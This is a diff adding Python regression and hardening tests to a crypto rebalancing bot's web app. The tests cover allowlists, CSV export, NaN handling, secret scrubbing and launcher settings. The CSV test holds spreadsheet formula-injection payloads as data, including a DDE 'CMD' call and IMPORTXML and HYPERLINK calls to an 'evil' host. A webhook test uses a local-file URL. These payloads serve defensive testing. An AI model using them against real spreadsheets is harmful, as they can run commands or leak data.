@@ -620,3 +620,252 @@ def test_speed_endpoint_exact_trade_summary_clear_chat_id_and_offline_assets(tmp
         emoji_re = re.compile(r"[\U0001F300-\U0001FAFF\u2600-\u27BF]")
         assert not emoji_re.search(n_res["title"])
         assert not emoji_re.search(n_res["message"])
+
+
+# =====================================================================
+# 7. v2.1.0 Production Upgrade Regression & Hardening Tests
+# =====================================================================
+
+
+def test_v210_version_consistency_and_offline_fonts_and_ico(tmp_path: Path):
+    """Verify v2.1.0 version across API/UI, all 6 Prompt TTFs (400-900), ICO icon & brand security."""
+    import re
+    from app import APP_VERSION
+
+    assert APP_VERSION == "2.1.0"
+    app = create_app(db_path=tmp_path / "v210_test.db", env_path=tmp_path / ".env")
+    with TestClient(app) as client:
+        health = client.get("/api/health").json()
+        assert health["ok"] is True
+        assert health["version"] == "2.1.0"
+
+        html = client.get("/").text
+        assert "v2.1.0" in html
+        assert html.count("v2.1.0") >= 3  # topbar, footer, about modal
+        emoji_re = re.compile(r"[\U0001F300-\U0001FAFF\u2600-\u27BF]")
+        assert not emoji_re.search(html)
+
+        # All 6 Prompt font weights (400-900) bundled & served offline
+        for weight_file in [
+            "Prompt-Regular.ttf",
+            "Prompt-Medium.ttf",
+            "Prompt-SemiBold.ttf",
+            "Prompt-Bold.ttf",
+            "Prompt-ExtraBold.ttf",
+            "Prompt-Black.ttf",
+        ]:
+            resp = client.get(f"/static/fonts/{weight_file}")
+            assert resp.status_code == 200, f"Missing bundled font: {weight_file}"
+            assert len(resp.content) > 50_000
+
+        # Windows .ico served for packaging & browser favicon
+        ico_brand = client.get("/brand/stupidbot-logo.ico")
+        assert ico_brand.status_code == 200
+        assert ico_brand.headers["content-type"].startswith("image/x-icon")
+        fav = client.get("/favicon.ico")
+        assert fav.status_code == 200
+
+        # Non-allowlisted brand extensions rejected cleanly
+        assert client.get("/brand/secrets.env").status_code == 404
+        assert client.get("/brand/nope.txt").status_code == 404
+
+
+def test_allowlist_validation_for_symbols_sides_timeframes_and_webhooks(tmp_path: Path):
+    """Symbol, side, regime, timeframe, and webhook URLs must enforce strict allowlists (clean 422)."""
+    from exchanges.market_feed import fetch_binance_hourly_dataframe
+
+    app = create_app(db_path=tmp_path / "allow_test.db", env_path=tmp_path / ".env")
+    with TestClient(app) as client:
+        assert client.get("/api/trades?symbol=INVALID").status_code == 422
+        assert client.get("/api/trades?side=SHORT").status_code == 422
+        assert client.get("/api/trades/export.csv?symbol=DOGE").status_code == 422
+        assert client.get("/api/trades/export.csv?side=MARGIN").status_code == 422
+        assert client.get("/api/analytics?regime=moon").status_code == 422
+        assert client.get("/api/analytics?timeframe=5m").status_code == 422
+        assert client.post("/api/backtest", json={"regime": "all", "timeframe": "15m"}).status_code == 422
+
+        # Valid allowlist filters work cleanly (case-insensitive)
+        assert client.get("/api/trades?symbol=btc&side=buy").status_code == 200
+        assert client.get("/api/analytics?regime=bull&timeframe=1h").status_code == 200
+
+        # Malicious non-http(s) webhook scheme rejected
+        bad_wh = client.put(
+            "/api/settings",
+            json={"exchange_mode": "paper", "discord_webhook_url": "file:///C:/Windows/win.ini"},
+        )
+        assert bad_wh.status_code == 422
+
+    # Exchange adapters enforce symbol/side allowlists
+    for adapter in (PaperExchangeAdapter(), BitkubAdapter(), BinanceAdapter()):
+        with pytest.raises(ValueError):
+            asyncio.run(adapter.place_market_order("DOGE", "BUY", 100.0, 0.2))
+        with pytest.raises(ValueError):
+            asyncio.run(adapter.place_market_order("BTC", "SHORT", 100.0, 62000.0))
+
+    with pytest.raises(ValueError):
+        asyncio.run(fetch_binance_hourly_dataframe(limit=250, interval="5m"))
+
+
+def test_csv_formula_injection_neutralization(tmp_path: Path):
+    """Exported CSV must prefix dangerous leading = + - @ \\t \\r strings with single quote."""
+    import csv
+    import io
+    from engine.rebalancer import ExecutedOrder
+
+    db_file = tmp_path / "csv_inj.db"
+    app = create_app(db_path=db_file, env_path=tmp_path / ".env")
+    db = app.state.db
+    dangerous_reasons = [
+        "=CMD|' /C calc'!A0",
+        "+SUM(1,2)",
+        "-1+1",
+        "@IMPORTXML('http://evil','//a')",
+        "  =HYPERLINK(\"http://evil\",\"click\")",
+    ]
+    orders = [
+        ExecutedOrder(
+            timestamp="2026-01-01T00:00:00+00:00",
+            symbol="BTC",
+            side="BUY",
+            quantity=0.01,
+            price=60000.0,
+            quote_amount=600.0,
+            fee=0.6,
+            reason=reason,
+            portfolio_value_after=10000.0,
+            drift_before=3.5,
+            regime="sideways",
+        )
+        for reason in dangerous_reasons
+    ]
+    db.record_trades(orders, mode="paper")
+
+    with TestClient(app) as client:
+        resp = client.get("/api/trades/export.csv")
+        assert resp.status_code == 200
+        rows = list(csv.DictReader(io.StringIO(resp.text)))
+        exported_reasons = [r["reason"] for r in rows]
+        for raw in dangerous_reasons:
+            assert f"'{raw}" in exported_reasons, f"CSV formula not neutralized for: {raw}"
+        # Numeric columns stay numeric (not quote-prefixed)
+        assert not rows[0]["quote_amount_usd"].startswith("'")
+
+
+def test_nan_infinity_rejected_across_all_write_endpoints(tmp_path: Path):
+    """NaN and Infinity must yield clean 422 (0 HTTP 500s) across config, reset, and backtest."""
+    app = create_app(db_path=tmp_path / "nan_all.db", env_path=tmp_path / ".env")
+    with TestClient(app) as client:
+        for method, path, body in [
+            ("PUT", "/api/config", '{"initial_capital": NaN}'),
+            ("PUT", "/api/config", '{"trading_fee_pct": Infinity}'),
+            ("POST", "/api/bot/reset", '{"initial_capital": -Infinity}'),
+            ("POST", "/api/backtest", '{"slippage_pct": NaN}'),
+            ("POST", "/api/backtest", '{"min_trade_usd": Infinity}'),
+        ]:
+            resp = client.request(
+                method,
+                path,
+                content=body,
+                headers={"Content-Type": "application/json"},
+            )
+            assert resp.status_code == 422, f"{method} {path} {body} -> {resp.status_code}"
+
+
+def test_notifier_response_body_secret_scrubbing():
+    """Upstream HTTP error text must also have secret tokens and webhook URLs scrubbed."""
+    tok = "999888777:AAH_VERY_SECRET_BOT_TOKEN"
+    wh = "https://discord.com/api/webhooks/12345/SECRET_HOOK_XYZ"
+    cleaned = AsyncNotifier._sanitize_text(
+        f"Upstream rejected token {tok} at {wh}",
+        [tok, wh],
+    )
+    assert tok not in cleaned
+    assert wh not in cleaned
+    assert cleaned.count("[REDACTED]") == 2
+
+
+def test_launcher_strict_loopback_ssl_certs_null_streams_and_packaging_files(monkeypatch):
+    """Verify strict 127.0.0.1 bind, certifi SSL setup, None-stream guard, manifest, version_info & build_exe."""
+    import os
+    import sys
+
+    import build_exe
+    import launcher
+
+    repo_root = Path(__file__).resolve().parent.parent
+
+    # 1. Strict 127.0.0.1 binding
+    assert launcher.BIND_HOST == "127.0.0.1"
+
+    # 2. SSL CA bundle configured via certifi
+    monkeypatch.delenv("SSL_CERT_FILE", raising=False)
+    monkeypatch.delenv("REQUESTS_CA_BUNDLE", raising=False)
+    ca_path = launcher._configure_ssl_certs()
+    assert ca_path is not None and Path(ca_path).exists()
+    assert os.environ["SSL_CERT_FILE"] == ca_path
+    assert os.environ["REQUESTS_CA_BUNDLE"] == ca_path
+
+    # 3. Safe UTF-8 guard when stdout/stderr are None (windowed/redirected Windows launch)
+    monkeypatch.setattr(sys, "stdout", None)
+    monkeypatch.setattr(sys, "stderr", None)
+    launcher._configure_console_utf8()
+    assert sys.stdout is not None and sys.stderr is not None
+    # Close opened devnull handles cleanly after test assertion
+    sys.stdout.close()
+    sys.stderr.close()
+
+    # 4. Windows manifest & PE VERSIONINFO & dual-format build_exe.py
+    manifest_text = (repo_root / "app.manifest").read_text(encoding="utf-8")
+    assert 'level="asInvoker"' in manifest_text
+    assert "PerMonitorV2" in manifest_text
+    assert 'version="2.1.0.0"' in manifest_text
+
+    ver_text = (repo_root / "version_info.txt").read_text(encoding="utf-8")
+    assert "(2, 1, 0, 0)" in ver_text
+    assert "Stupid Bot (@nutthawut10)" in ver_text
+    assert "MIT License" in ver_text
+
+    assert str(build_exe.DEFAULT_BUILD_ROOT) == r"D:\stupidbot-render\exe_build\rebalancer_v2"
+    assert build_exe.EXE_BASE_NAME == "StupidBot_Rebalancer_v2.1.0"
+    assert build_exe.PORTABLE_ZIP_NAME == "StupidBot_Rebalancer_v2.1.0_Portable_Win64.zip"
+    cmd = build_exe._common_pyinstaller_args(
+        work_dir=repo_root / "tmp_work",
+        dist_dir=repo_root / "tmp_dist",
+        spec_dir=repo_root / "tmp_spec",
+    )
+    assert "--noupx" in cmd
+    assert "--manifest" in cmd
+    assert "--version-file" in cmd
+    assert "--icon" in cmd
+    assert "certifi" in cmd
+
+
+def test_concurrent_backtest_cache_thread_safety():
+    """Concurrent run_backtest invocations across threads must stay thread-safe and deterministic."""
+    from concurrent.futures import ThreadPoolExecutor
+
+    cfg = RebalancerConfig(initial_capital=10000.0, ema200_filter_enabled=True)
+    regimes = ["all", "bull", "sideways", "bear", "all", "bull", "sideways", "bear"]
+    with ThreadPoolExecutor(max_workers=4) as pool:
+        results = list(pool.map(lambda r: run_backtest(cfg, regime=r), regimes))  # type: ignore[arg-type]
+
+    assert len(results) == 8
+    assert results[0]["summary"]["primary"] == results[4]["summary"]["primary"]
+    assert results[1]["summary"]["primary"] == results[5]["summary"]["primary"]
+    assert results[2]["summary"]["primary"] == results[6]["summary"]["primary"]
+    assert results[3]["summary"]["primary"] == results[7]["summary"]["primary"]
+
+
+def test_chart_data_labels_and_xss_guard_in_frontend_js():
+    """All 8 charts in static/app.js must declare data labels & hideOverlap, with full escapeHtml."""
+    repo_root = Path(__file__).resolve().parent.parent
+    js = (repo_root / "static" / "app.js").read_text(encoding="utf-8")
+    assert "APP_VERSION = '2.1.0'" in js
+    assert "&#39;" in js  # single-quote XSS escaping
+    assert "endLabel:" in js
+    assert "markPoint:" in js
+    assert "markLine:" in js
+    assert "barDataWithLabels(" in js
+    assert "labelLayout: { hideOverlap: true" in js
+    assert "isDarkCell ? '#FFFFFF' : '#111827'" in js
+    assert "parseNumOrDefault(" in js
